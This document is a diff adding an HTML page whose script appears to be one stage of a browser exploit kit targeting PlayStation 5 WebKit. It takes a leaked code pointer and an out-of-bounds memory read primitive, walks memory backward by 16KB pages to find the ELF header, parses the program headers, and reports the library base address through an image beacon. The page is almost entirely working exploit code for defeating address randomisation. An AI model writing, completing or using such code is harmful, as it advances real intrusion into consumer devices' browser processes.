@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>W701</title></head><body>
+<h3>V701 ELF backward-walk (spec-ready, base pointer required)</h3>
+<script>
+// Beacon transport (kit standard)
+var BK='/beacon/';
+function bk(t,m){ var im=new Image(); im.src=BK+'W701-'+t+'|'+encodeURIComponent(String(m)).slice(0,140)+'?n='+Math.random(); }
+
+// CONFIG: paste a leaked code pointer here (decimal or 0x hex string) when a leak lands on this bench.
+var CODE_PTR_STR = (location.hash.length>1 ? location.hash.slice(1) : "");  // e.g. #0x82ae6a398
+
+var ELF_MAGIC = 0x464c457fn;       // bytes 7f 45 4c 46 read little-endian as qword-dw = 0x464C457F
+var PAGE = 0x4000n;                  // PS5 16KB pages
+var MAX_BACK = 256n;                 // 256 pages * 16KB = 4MB back-search budget
+var MAX_FWD  = 64n;                  // then 1MB forward (in case alignment was off)
+
+function readQWORD(addr){
+  // Read channel on THIS bench is pending (APNG-decoder answer). Options, in order of availability:
+  //  1) OOB BigUint64Array once leak+length-corruption lands  2) injected mock via ?base= for harness test
+  if (typeof window.OOB !== 'undefined' && window.OOB) {
+    try {
+      var q = window.OOB[(addr - window.OOB_BASE) / 8n];
+      return (typeof q === 'bigint') ? q : null;   // past-view reads are undefined, NOT throws
+    } catch(e){ return null; }
+  }
+  return null;
+}
+
+function scan(name, start, steps, dir){
+  // start: page-aligned BigInt. dir: -1n back, +1n fwd. Checks one qword per page step.
+  steps = BigInt(steps); dir = BigInt(dir);
+  var a = start, found = null, probed = 0;
+  for (var i=0n; i<steps; i=i+1n){ var q = readQWORD(a);
+    probed++;
+    if (q !== null && ((q & 0xFFFFFFFFn) === ELF_MAGIC)){ found = a; break; }
+    a += dir*PAGE;
+  }
+  bk(name, 'probed='+probed+' '+(found!==null?('HIT base=0x'+found.toString(16)):'miss'));
+  return found;
+}
+
+function elfHeader(base){
+  // after hit: read ELF header fields via readQWORD
+  try{
+    var ident8 = readQWORD(base);
+    var e_phoff = readQWORD(base + 0x20n);
+    var e_shoff = readQWORD(base + 0x28n);
+    var e_phentsize = readQWORD(base + 0x36n) & 0xFFFFn;
+    var e_phnum     = readQWORD(base + 0x38n) & 0xFFFFn;
+    bk('ELFHDR','ident_lo=0x'+(ident8||0n).toString(16)+' phoff=0x'+(e_phoff||0n).toString(16)+
+                ' shoff=0x'+(e_shoff||0n).toString(16)+' phnum='+(e_phnum||0n).toString(10));
+    return {e_phoff:e_phoff,e_phnum:e_phnum};
+  }catch(e){ bk('ELFHDR','ERR '+e.name); return null; }
+}
+
+function walkDyn(hdr, base){
+  // walk PT_DYNAMIC looking for DT_DEBUG/PT_GNU_RELRO style anchors; report phdr entries RX ranges
+  if(!hdr) return;
+  var n = hdr.e_phnum, found=0;
+  for(var i=0n;i<n && i<64n;i=i+1n){
+    var ph = base + hdr.e_phoff + i*0x38n;   // 64-bit ELF phdr = 56B
+    var p_type = (readQWORD(ph)||0n) & 0xFFFFFFFFn;   // p_type is u32; flags live in the high half
+    var p_flags= ((readQWORD(ph)>>32n)||0n) & 0xFFFFFFFFn;
+    if(p_type===1n){ // PT_LOAD
+      var p_vaddr=readQWORD(ph+0x10n), p_memsz=readQWORD(ph+0x30n);
+      bk('LOAD'+String(i),'va=0x'+(p_vaddr||0n).toString(16)+' sz=0x'+(p_memsz||0n).toString(16)+' fl='+p_flags);
+      found++;
+    }
+  }
+  bk('DYNPH','loads='+found+' phnum='+n);
+}
+
+function main(){
+  bk('BOOT','v1 cfg='+(CODE_PTR_STR?CODE_PTR_STR.slice(0,18):'none')+' oob='+(typeof window.OOB!=='undefined'));
+  if(!CODE_PTR_STR){ bk('DONE','no-base: pass #0xADDR or set CODE_PTR_STR + window.OOB/OOB_BASE'); return; }
+  if(typeof window.OOB==='undefined'){ bk('DONE','no-read-channel: need window.OOB BigUint64Array + OOB_BASE'); return; }
+  var ptr = BigInt(CODE_PTR_STR);
+  var aligned = ptr & ~0x3FFFn;
+  bk('ALIGNED','ptr=0x'+ptr.toString(16)+' aligned=0x'+aligned.toString(16));
+  var base = scan('BACK', aligned, MAX_BACK, -1n);
+  if(base===null) base = scan('FWD', aligned+PAGE, MAX_FWD, 1n);
+  if(base===null){ bk('DONE','ELF-not-found within '+(MAX_BACK+MAX_FWD)+' pages'); return; }
+  var hdr = elfHeader(base);
+  walkDyn(hdr, base);
+  bk('WEBKITBASE','0x'+base.toString(16)+' delta=0x'+(ptr-base).toString(16));
+  bk('DONE','ok');
+}
+try{ main(); }catch(e){ bk('FATAL', e.name+':'+String(e.message).slice(0,80)); }
+</script>
+</body></html>
